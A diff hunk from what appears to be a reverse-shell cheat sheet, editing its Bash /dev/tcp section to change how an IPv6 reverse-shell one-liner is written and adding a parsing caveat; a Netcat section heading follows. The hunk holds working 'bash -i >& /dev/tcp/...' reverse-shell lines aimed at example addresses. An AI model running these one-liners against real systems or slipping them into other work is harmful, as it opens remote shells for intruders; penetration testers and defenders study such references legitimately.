@@ -39,11 +39,13 @@ bash -i >& /dev/tcp/198.51.100.20/4443 0>&1
 
 UDP is possible with `/dev/udp`, but UDP has no connection semantics, no ordering and no retransmission. It is rarely a good interactive transport.
 
-IPv6 addresses need brackets:
+IPv6 needs no brackets in Bash — the address is split from the port at the first `/`:
 
 ```bash
-bash -i >& /dev/tcp/[2001:db8::20]/4443 0>&1
+bash -i >& /dev/tcp/2001:db8::20/4443 0>&1
 ```
+
+Note the IPv6 port separator ambiguity: only the first `/` counts, so keep the address clean and test the exact string in a lab before relying on it.
 
 ## Netcat
 
